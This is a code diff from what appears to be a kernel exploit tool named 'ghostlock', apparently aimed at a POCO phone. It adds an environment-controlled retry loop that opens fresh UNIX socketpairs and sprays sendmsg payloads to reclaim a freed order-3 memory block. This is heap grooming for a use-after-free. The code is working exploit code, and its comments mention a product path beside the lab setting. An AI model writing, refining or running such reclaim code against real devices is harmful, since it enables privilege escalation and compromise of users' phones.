@@ -1730,6 +1730,42 @@ namespace ghostlock::support {
                     break;
                 }
             }
+            /* Lab lever (2026-12-11): on the POCO the freed unmovable
+             * order-3 block is left free while the vehicle's allocations take
+             * other blocks (the unmovable order-3 supply is tiny and ambient
+             * frees keep adding entries ahead of ours). Retry the payload send
+             * in fresh, spaced socketpairs; every pair stays open so a later
+             * round's frag still holds the block if it wins. Lab-only: the
+             * product path (no lever) keeps the single send burst. */
+            int32_t lab_reclaim_rounds = 0;
+            if (const char *v = getenv("GHOSTLOCK_LAB_RECLAIM_ROUNDS")) {
+                const int n = atoi(v);
+                if (n > 0 && n <= 64) lab_reclaim_rounds = n;
+            }
+            for (int32_t round = 0; round < lab_reclaim_rounds; round++) {
+                struct timespec settle = {0, 1000000};
+                (void) nanosleep(&settle, nullptr);
+                std::array<int32_t, 2> retry_sv{-1, -1};
+                if (socketpair(AF_UNIX, SOCK_STREAM, 0, retry_sv.data()) != 0) {
+                    break;
+                }
+                int32_t retry_sndbuf = 1 << 20;
+                setsockopt(retry_sv[0], SOL_SOCKET, SO_SNDBUF, &retry_sndbuf,
+                           sizeof(retry_sndbuf));
+                const int32_t retry_flags = fcntl(retry_sv[0], F_GETFL, 0);
+                if (retry_flags >= 0) {
+                    fcntl(retry_sv[0], F_SETFL, retry_flags | O_NONBLOCK);
+                }
+                int32_t retry_sent = 0;
+                for (int32_t i = 0; i < reclaim_sends; i++) {
+                    errno = 0;
+                    if (sendmsg(retry_sv[0], &msg, MSG_DONTWAIT) <= 0) break;
+                    retry_sent++;
+                }
+                pr_info("[lab] reclaim retry round=%d sent=%d\n", round,
+                        retry_sent);
+                if (lab_watch_on && lab_watch.hits() > 0) break;
+            }
         }
         if (lab_watch_on) {
             const uint64_t lab_hits = lab_watch.hits();
